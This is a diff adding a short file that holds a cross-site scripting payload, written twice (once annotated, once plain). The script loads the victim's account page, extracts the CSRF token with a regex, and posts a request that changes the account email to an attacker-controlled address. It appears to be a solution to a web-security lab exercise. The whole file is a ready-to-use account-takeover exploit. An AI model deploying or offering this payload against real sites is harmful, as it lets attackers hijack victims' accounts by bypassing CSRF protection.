@@ -1,0 +1,32 @@
+<script>
+    var req = new XMLHttpRequest();
+    req.onload = handleResponse;
+    // 1. GET request to /my-account
+    req.open('get','/my-account',true);
+    req.send();
+    // 2. GET response
+    function handleResponse() {
+        // 3. Extract CSRF token from response
+        var token = this.responseText.match(/name="csrf" value="(\w+)"/)[1];
+        // 4. POST request to /my-account/change-email with new email and CSRF token
+        var changeReq = new XMLHttpRequest();
+        changeReq.open('post', '/my-account/change-email', true);
+        // 5. Append CSRF token and new email to request body and send request
+        changeReq.send('csrf='+token+'&email=evil@attacker.com')
+    };
+</script>
+
+
+<!-- Example below -->
+<script>
+var req = new XMLHttpRequest();
+req.onload = handleResponse;
+req.open('get','/my-account',true);
+req.send();
+function handleResponse(){
+    var token = this.responseText.match(/name="csrf" value="(\w+)"/)[1];
+    var changeReq = new XMLHttpRequest();
+    changeReq.open('post', '/my-account/change-email', true);
+    changeReq.send('csrf='+token+'&email=evil@attacker.com')
+};
+</script>
